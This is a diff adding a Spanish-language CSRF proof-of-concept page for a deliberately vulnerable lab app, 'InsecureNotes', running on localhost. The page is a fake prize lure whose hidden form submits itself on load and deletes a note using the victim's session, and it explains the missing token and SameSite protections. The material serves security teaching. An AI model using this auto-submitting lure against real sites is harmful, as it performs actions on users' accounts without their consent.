@@ -1,0 +1,103 @@
+<!-- 
+    =============================================
+    ARCHIVO DE ATAQUE CSRF - Solo para fines educativos
+    =============================================
+    
+    INSTRUCCIONES:
+    1. La víctima debe tener sesión activa en http://localhost:8000
+    2. Abrir este archivo en el MISMO navegador donde la víctima tiene sesión
+    3. El formulario oculto se enviará automáticamente y eliminará la nota con id=1
+    
+    Esto funciona porque:
+    - No hay token CSRF en el endpoint de eliminación
+    - La cookie de sesión se envía automáticamente con el POST
+    - No hay verificación de SameSite en la cookie
+-->
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>¡Felicitaciones! Has ganado un premio</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #f093fb 0%, #f5576c 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .premio-card {
+            background: white;
+            padding: 50px;
+            border-radius: 20px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+            text-align: center;
+            max-width: 500px;
+        }
+        .premio-card .emoji {
+            font-size: 80px;
+            margin-bottom: 20px;
+            animation: bounce 1s infinite;
+        }
+        @keyframes bounce {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-15px); }
+        }
+        .premio-card h1 {
+            color: #333;
+            font-size: 28px;
+            margin-bottom: 12px;
+        }
+        .premio-card p {
+            color: #666;
+            font-size: 16px;
+            line-height: 1.6;
+        }
+        .attack-info {
+            background: #f8d7da;
+            border: 1px solid #f5c6cb;
+            color: #721c24;
+            padding: 16px;
+            border-radius: 10px;
+            margin-top: 24px;
+            font-size: 14px;
+            text-align: left;
+        }
+    </style>
+</head>
+<body>
+    <div class="premio-card">
+        <div class="emoji">🎉</div>
+        <h1>¡Ganaste un premio!</h1>
+        <p>Haz clic aquí para reclamar tu premio exclusivo...</p>
+
+        <!-- FORMULARIO OCULTO - ATAQUE CSRF -->
+        <!-- Este formulario se envía automáticamente al cargar la página -->
+        <form id="csrf-attack" method="POST" action="http://localhost:8000/notas/eliminar.php" style="display:none;">
+            <input type="hidden" name="id" value="1">
+        </form>
+
+        <script>
+            // El formulario se envía automáticamente cuando la víctima abre esta página
+            // Si la víctima tiene sesión activa en localhost:8000, la nota con id=1 será eliminada
+            document.getElementById("csrf-attack").submit();
+        </script>
+
+        <div class="attack-info">
+            <strong>⚠️ ATAQUE CSRF EJECUTADO</strong><br><br>
+            Al cargar esta página, se envió automáticamente un formulario POST a 
+            <code>http://localhost:8000/notas/eliminar.php</code> con <code>id=1</code>.<br><br>
+            Si tenías una sesión activa en InsecureNotes, la nota con ID 1 fue eliminada 
+            sin tu consentimiento. Esto es posible porque:
+            <ul style="margin-top: 8px; padding-left: 20px;">
+                <li>No hay token CSRF en el formulario de eliminación</li>
+                <li>La cookie de sesión no tiene restricción SameSite</li>
+                <li>El endpoint no verifica el origen de la petición</li>
+            </ul>
+        </div>
+    </div>
+</body>
+</html>
